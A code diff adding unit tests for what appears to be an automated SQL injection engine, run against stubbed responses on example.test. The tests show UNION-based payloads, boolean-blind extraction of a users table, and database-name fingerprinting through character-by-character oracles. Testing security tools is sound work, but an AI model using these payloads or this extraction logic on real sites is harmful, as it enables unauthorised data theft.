@@ -1051,3 +1051,118 @@ def test_boolean_differential_normalizes_html_escaped_reflection():
         '"detection":"active_boolean_differential"' in item.evidence_json
         for item in result.findings
     )
+
+
+
+def test_mysql_worker_union_verification_preserves_assessed_quote_style():
+    from swarm.engines.sql.engine import _verify_mysql_union_columns
+
+    url = "https://example.test/item?id=7"
+    context = classify_parameter_context("id", "7")
+    sent = []
+
+    def request(candidate):
+        from urllib.parse import parse_qs, unquote_plus, urlsplit
+        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["id"][0])
+        sent.append(payload)
+        body = b"SWARM_UCOL_04_7F3A91 SWARM_UCOL_05_7F3A91"
+        return response(candidate, body)
+
+    visible = _verify_mysql_union_columns(
+        url, "id", "7", context, 8, request, lambda *_args: None,
+        quote_style="single",
+    )
+    assert visible == (3, 4)
+    assert len(sent) == 2
+    assert all(value.startswith("7' AND 1=2 UNION ALL SELECT ") for value in sent)
+
+
+def test_mysql_boolean_dump_extracts_selected_row_with_bounded_oracle():
+    import re
+    from urllib.parse import parse_qs, unquote_plus, urlsplit
+    from swarm.engines.sql.engine import dump_mysql_table_data
+
+    url = "https://example.test/item?id=7"
+    baseline_body = b"<html>record found</html>"
+    false_body = b"<html>no record</html>"
+    calls = []
+
+    def request(candidate):
+        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["id"][0])
+        calls.append(payload)
+        if payload.endswith(" AND 1=2"):
+            return response(candidate, false_body)
+        if payload.endswith(" AND 1=1"):
+            return response(candidate, baseline_body)
+        encoded = "1416c696365" if "LIMIT 0,1" in payload else "0"
+        length_match = re.search(r"LENGTH\(COALESCE\(\(.*?\),''\)\)>(\d+)", payload)
+        if length_match:
+            return response(candidate, baseline_body if len(encoded) > int(length_match.group(1)) else false_body)
+        char_match = re.search(r"ASCII\(SUBSTRING\(COALESCE\(\(.*?\),''\),(\d+),1\)\)>(\d+)", payload)
+        if char_match:
+            position, threshold = map(int, char_match.groups())
+            value = ord(encoded[position - 1]) if position <= len(encoded) else 0
+            return response(candidate, baseline_body if value > threshold else false_body)
+        below_match = re.search(r"ASCII\(SUBSTRING\(COALESCE\(\(.*?\),''\),(\d+),1\)\)<32", payload)
+        if below_match:
+            position = int(below_match.group(1))
+            value = ord(encoded[position - 1]) if position <= len(encoded) else 0
+            return response(candidate, baseline_body if value < 32 else false_body)
+        above_match = re.search(r"ASCII\(SUBSTRING\(COALESCE\(\(.*?\),''\),(\d+),1\)\)>126", payload)
+        if above_match:
+            position = int(above_match.group(1))
+            value = ord(encoded[position - 1]) if position <= len(encoded) else 0
+            return response(candidate, baseline_body if value > 126 else false_body)
+        return response(candidate, baseline_body)
+
+    rows = dump_mysql_table_data(
+        url, "id", request, database_name="store", table_name="users",
+        columns=("username",), boolean_true_suffix=" AND 1=1",
+        boolean_false_suffix=" AND 1=2", baseline=response(url, baseline_body),
+        max_rows=10,
+    )
+    assert rows == (("Alice",),)
+    assert len(calls) <= 32000
+
+
+def test_boolean_current_database_detects_postgresql_without_error_fingerprint():
+    import re
+    from urllib.parse import parse_qs, unquote_plus, urlsplit
+    from swarm.engines.sql.engine import enumerate_boolean_current_database
+
+    url = "https://example.test/item?id=7"
+    database = "kingdom_gourmet"
+    baseline_body = b"<html>record found</html>"
+    false_body = b"<html>no record</html>"
+
+    def request(candidate):
+        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["id"][0])
+        if payload.endswith(" AND 1=2"):
+            return response(candidate, false_body)
+        if payload.endswith(" AND 1=1"):
+            return response(candidate, baseline_body)
+        if "DATABASE()" in payload or "DB_NAME()" in payload or "SYS_CONTEXT(" in payload:
+            return response(candidate, b"SQL syntax error")
+        if "current_database()" not in payload:
+            return response(candidate, b"SQL syntax error")
+        length_match = re.search(r"LENGTH\(COALESCE\(\(.*?\),''\)\)(>=|<|>)(\d+)", payload)
+        if length_match:
+            op, threshold = length_match.group(1), int(length_match.group(2))
+            length = len(database)
+            result = length >= threshold if op == ">=" else length < threshold if op == "<" else length > threshold
+            return response(candidate, baseline_body if result else false_body)
+        char_match = re.search(r"ASCII\(SUBSTRING\(COALESCE\(\(.*?\),''\),(\d+),1\)\)(<|>)(\d+)", payload)
+        if char_match:
+            position, op, threshold = char_match.groups()
+            code = ord(database[int(position) - 1]) if int(position) <= len(database) else 0
+            result = code < int(threshold) if op == "<" else code > int(threshold)
+            return response(candidate, baseline_body if result else false_body)
+        return response(candidate, baseline_body)
+
+    result = enumerate_boolean_current_database(
+        url, "id", request, baseline=response(url, baseline_body),
+        boolean_true_suffix=" AND 1=1", boolean_false_suffix=" AND 1=2",
+    )
+    assert result.database_name == database
+    assert result.schemas == (database,)
+    assert result.extraction_mode == "boolean-postgresql"
